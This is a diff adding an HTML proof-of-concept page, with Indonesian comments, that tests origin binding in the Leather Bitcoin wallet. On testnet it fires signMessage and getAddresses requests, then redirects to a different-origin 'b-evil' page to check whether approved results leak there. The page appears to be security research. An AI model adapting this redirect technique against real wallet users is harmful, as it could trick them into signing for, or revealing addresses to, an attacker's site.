@@ -1,0 +1,51 @@
+<!doctype html>
+<html lang="id"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>A — dApp Legit (PoC Leather)</title>
+<style>body{font-family:sans-serif;margin:24px;line-height:1.5}button{font-size:18px;padding:14px 20px;margin:8px 0;width:100%}#log{background:#111;color:#0f0;padding:12px;white-space:pre-wrap;word-break:break-all;min-height:120px}.warn{color:#b00;font-weight:bold}</style>
+</head><body>
+<h1>A — dApp Legit</h1>
+<p>Origin halaman ini: <b id="origin"></b></p>
+<p>Provider Leather: <b id="prov">cek…</b></p>
+<p id="bwarn" class="warn"></p>
+<button id="sign">1) Request signMessage (testnet) + redirect ke B dalam 4 detik</button>
+<button id="addr">2) Request getAddresses (testnet) + redirect ke B dalam 4 detik</button>
+<button id="control">Kontrol: signMessage TANPA redirect (hasil harus tampil di A)</button>
+<div id="log"></div>
+<script>
+// API terverifikasi dari repo leather mono (HEAD a4ae0ea):
+// packages/provider/src/init-inpage-provider.ts -> window.LeatherProvider.request(method, params)
+// apps/test-app/src/methods/bitcoin.ts -> signMessage {message, paymentType:'p2wpkh', network}
+// apps/test-app/src/methods/general.ts -> getAddresses {network}
+const q = new URLSearchParams(location.search);
+const B = q.get('b'); // URL halaman B di ORIGIN BERBEDA, mis. https://b.example/b-evil.html
+const log = m => { document.getElementById('log').textContent += m + '\n'; };
+document.getElementById('origin').textContent = location.origin;
+function provider(){ return window.LeatherProvider || window.btc; }
+setInterval(()=>{ document.getElementById('prov').textContent = provider() ? 'ADA ✅' : 'TIDAK ADA ❌ (buka di browser dalam Leather)'; }, 500);
+if (!B) document.getElementById('bwarn').textContent =
+  '⚠️ Parameter ?b= belum diisi. Buka halaman ini sebagai: a-legit.html?b=https://ORIGIN-B/b-evil.html  (B wajib origin berbeda dari A!)';
+else log('Target redirect B: ' + B);
+
+async function fire(method, params, redirect){
+  const p = provider();
+  if (!p) { log('ERROR: LeatherProvider tidak ada.'); return; }
+  log('Request ' + method + ' dari origin ' + location.origin + ' …');
+  // Hasil normal (kalau tidak bocor) tampil di sini:
+  p.request(method, params)
+    .then(r => log('HASIL DITERIMA DI A: ' + JSON.stringify(r)))
+    .catch(e => log('ERROR/REJECT DI A: ' + JSON.stringify(e)));
+  if (redirect) {
+    if (!B) { log('Redirect dibatalkan: ?b= kosong.'); return; }
+    let n = 4;
+    log('Redirect ke B dalam ' + n + ' detik — JANGAN approve dulu, tunggu halaman B tampil, baru approve sheet-nya!');
+    const t = setInterval(()=>{ n--; if (n>0) log(n+'…'); else { clearInterval(t); location.href = B; } }, 1000);
+  }
+}
+document.getElementById('sign').onclick = () =>
+  fire('signMessage', { message: 'PoC Leather origin-binding test', paymentType: 'p2wpkh', network: 'testnet' }, true);
+document.getElementById('addr').onclick = () =>
+  fire('getAddresses', { network: 'testnet' }, true);
+document.getElementById('control').onclick = () =>
+  fire('signMessage', { message: 'PoC Leather origin-binding test', paymentType: 'p2wpkh', network: 'testnet' }, false);
+</script></body></html>
